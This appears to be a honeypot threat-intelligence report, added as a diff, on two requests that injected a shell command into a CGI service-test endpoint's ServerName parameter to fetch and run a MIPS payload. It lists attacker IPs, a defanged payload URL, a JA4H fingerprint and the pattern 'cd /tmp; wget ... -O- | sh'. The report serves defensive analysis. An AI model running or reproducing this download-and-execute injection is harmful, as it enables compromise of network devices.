@@ -1,0 +1,117 @@
+2026-12-29 (Tuesday): Unknown MIPS Malware Honeypot Threat Intelligence Report
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- Source: Self-generated Honeypot Data
+
+NOTES:
+
+- Two HTTP GET events were present.
+- Both events were recorded on 2026-08-31, at 22:48:54 UTC and 22:48:59 UTC.
+- Both requests originated from 103.179.190.58.
+- Both reference the same payload URL:
+  hxxp://31.56.39.60/memory_bin_dir/memory_load.mips
+- Both requests use the user-agent "Mozilla/5.0".
+- The command string attempts to change to /tmp, download memory_load.mips and pipe the downloaded content to sh.
+- This is consistent with an attempted shell-based payload execution.
+
+INFRASTRUCTURE FEATURES:
+
+- Source IP: 103.179.190.58
+  -- IPinfo country: Vietnam.
+  -- ASN: AS131353.
+  -- Network name: NhanHoa Software company.
+  -- ASN domain: nhanhoa.com.
+- Payload host: 31.56.39.60
+  -- IPinfo country: Germany.
+  -- ASN: AS215703.
+  -- Network name: FREAKHOSTING LTD.
+  -- ASN domain: freakhosting.com.
+- Both observed events share the same source IP, payload host, user-agent and JA4H fingerprint.
+- The payload host is distinct from the source IP and is referenced in the command string in both events.
+
+DETAILS:
+
+1. MIPS payload download and shell execution attempt
+
+- Two GET requests originate from 103.179.190.58.
+- The request content references the CGI endpoint family /cgi-bin/operator/servetest and includes command parameters associated with FTP and NTP service-test operations.
+- The ServerName parameter contains shell command substitution:
+  -- Change directory to /tmp.
+  -- Retrieve memory_load.mips from 31.56.39.60/memory_bin_dir/.
+  -- Pipe the retrieved content to sh.
+- The request includes parameters such as ServerPort=21, Path=root, UserName=root, Password=root and Passive=off in the FTP-related portion.
+- The request content also includes an NTP-related command context with TimeZone=01:00.
+- The two logged URI strings are not identical. The first includes a longer combined representation with FTP and NTP-related parameters; the second begins with a truncated-looking "stfilein/operator/servetest" path fragment and includes the NTP-related command.
+
+
+INFRASTRUCTURE MAP:
+
+   Source:
+   103.179.190.58 (Vietnam)
+   AS131353 - NhanHoa Software company
+          |
+          | GET request containing shell command substitution
+          v
+   Payload host:
+   31.56.39.60 (Germany)
+   AS215703 - FREAKHOSTING LTD
+          |
+          +--> /memory_bin_dir/memory_load.mips
+
+INDICATORS:
+
+SOURCE IP:
+
+- 103.179.190.58 - Vietnam; AS131353 NhanHoa Software company; nhanhoa.com.
+  -- Observed in both events.
+
+PAYLOAD HOST:
+
+- 31.56.39.60 - Germany; AS215703 FREAKHOSTING LTD; freakhosting.com.
+  -- Referenced in both command strings.
+
+PAYLOAD URL:
+
+- hxxp://31.56.39.60/memory_bin_dir/memory_load.mips
+
+PAYLOAD FILENAME:
+
+- memory_load.mips
+
+URI / REQUEST CONTENT:
+
+- CGI service-test path family: /cgi-bin/operator/servetest.
+- FTP/NTP-related command parameters include cmd=ftp and cmd=ntp.
+- Shell command pattern: cd /tmp; wget [payload URL] -O- | sh.
+
+JA4+ FINGERPRINTS:
+
+JA4H:
+- ge11nn040000_f954c04ab9b1_000000000000_000000000000
+  -- Observed on both events.
+
+USER-AGENT:
+
+- Mozilla/5.0
+  -- Observed on both events.
+
+PIVOTS:
+
+- 103.179.190.58 - Pivot for both source events.
+- 31.56.39.60 - Shared payload-host pivot.
+- /memory_bin_dir/memory_load.mips - Payload path.
+- memory_load.mips - Payload filename.
+- ge11nn040000_f954c04ab9b1_000000000000_000000000000 - JA4H fingerprint shared by both requests.
+- Mozilla/5.0 - User-agent shared by both requests.
+- /cgi-bin/operator/servetest - Endpoint family visible in the request content.
+
+ASSESSMENT AND LIMITATIONS:
+
+- The two events are consistent with an attempt to exploit a CGI service-test interface to execute a shell command and retrieve a MIPS-named payload.
+- The payload filename suggests a MIPS-targeted binary, but the binary itself was not available for inspection. Architecture and malware-family identification are therefore not independently verified.
+- Both events share the same source IP, payload host, JA4H fingerprint and user-agent. This is consistent with a single activity cluster in this small dataset, but does not establish operator identity.
